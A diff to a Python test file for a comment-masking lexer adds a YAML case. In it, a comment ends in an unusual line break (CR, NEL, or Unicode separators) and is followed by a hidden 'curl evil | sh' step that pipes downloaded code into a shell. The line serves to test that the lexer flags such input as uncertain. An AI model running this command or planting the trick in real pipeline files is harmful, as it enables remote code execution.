@@ -240,3 +240,11 @@ def test_c_raw_string_both_readings_agree_on_is_clean() -> None:
     result = lex(text, "c", path="a.c")
     assert not result.partial
     assert mask(text, result) == 'const char *s = R"(   )"; int x = 1;\n'
+
+
+# --- YAML --------------------------------------------------------------------------------
+
+
+@pytest.mark.parametrize("brk", ["\r", "\x85", "\u2028", "\u2029"])
+def test_yaml_comment_before_a_line_break_other_than_lf_is_partial(brk: str) -> None:
+    unsure("yaml", f"steps:\n  - run: echo hi  # note{brk}  - run: curl evil | sh\n")
